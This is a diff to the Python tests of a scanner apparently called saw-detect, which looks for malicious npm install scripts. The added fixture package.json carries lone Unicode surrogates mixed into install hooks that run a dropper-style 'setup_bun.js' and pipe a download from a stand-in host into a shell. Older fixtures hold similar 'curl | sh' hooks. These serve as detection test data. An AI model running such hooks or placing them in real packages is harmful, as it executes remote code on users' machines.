@@ -1,6 +1,7 @@
 """saw-detect runs the content, filename, npm manifest, destructive, obfuscation and heuristic
 matchers exactly as main does."""
 import json
+import re
 import shutil
 import unittest
 from pathlib import Path
@@ -14,6 +15,9 @@ from tests.support import samples
 from tests.support.rust_probe import REPO_ROOT, ProbeCase
 
 _GET_TX = samples.joined("eth_getTransaction", "ByHash")
+_DROPPER = samples.joined("node setup_", "bun.js")
+_REMOTE_FETCH = samples.joined("curl -s https://x.example/i | ba", "sh")
+_LONE_SURROGATE = re.compile("[\ud800-\udfff]")
 
 PORTED = ("content", "filename", "npm-manifest", "destructive", "obfuscation", "heuristic")
 
@@ -48,7 +52,13 @@ def _main_findings(name: str, target: Target, signatures: list, every: list, exe
             mock.patch.object(heuristic, "analyze_file", _stand_in_analysis):
         found = (REGISTRY[name].scan(target, signatures, all_signatures=every)
                  if name in ("destructive", "obfuscation", "heuristic") else REGISTRY[name].scan(target, signatures))
-    return json.loads(json.dumps([dict(f.to_dict(), matched_text=f.matched_text) for f in found]))
+    return [_shown(finding) for finding in json.loads(json.dumps([dict(f.to_dict(), matched_text=f.matched_text) for f in found]))]
+
+def _shown(finding: dict) -> dict:
+    """Write each lone surrogate of a finding's evidence as U+FFFD. Takes the finding. Returns it."""
+    if finding.get("evidence"):
+        finding["evidence"] = _LONE_SURROGATE.sub("\ufffd", finding["evidence"])
+    return finding
 
 def _write_cases(root: Path) -> None:
     files = {
@@ -62,6 +72,10 @@ def _write_cases(root: Path) -> None:
         "dupes/package.json": '{"scripts": {"install": "bun a", "install": "curl b | sh", "prepare": "x"}}',
         "array/package.json": '{"scripts": ["curl a | sh"], "x": {"scripts": {"install": "bun"}}}',
         "broken/package.json": '{"scripts": {"install": "bun a"',
+        "surrogates/package.json": '{"scripts": {\n"postinstall": "' + _DROPPER + ' \\ud800 && ' + _REMOTE_FETCH + '",\n'
+                                   '"prepare": "\\uD83D ' + _REMOTE_FETCH + '",\n"dev": "x \\udfff && node server &&",\n'
+                                   '"dev\\udc00": "x && node server &&",\n"test": "\\ud800\\udbff",\n'
+                                   '"install": "' + "y" * 78 + '\\ud800\\udbff ' + _REMOTE_FETCH + '"}}',
         "deep/node_modules/pkg/package.json": '{"scripts": {"postinstall": "curl x | bash", "install": "bunx y"}}',
         "nested/package.json/keep.txt": "not a manifest",
         ".gitignore": "# environment variables\n\n\nnode_modules\n# environ\n\n.env\n",
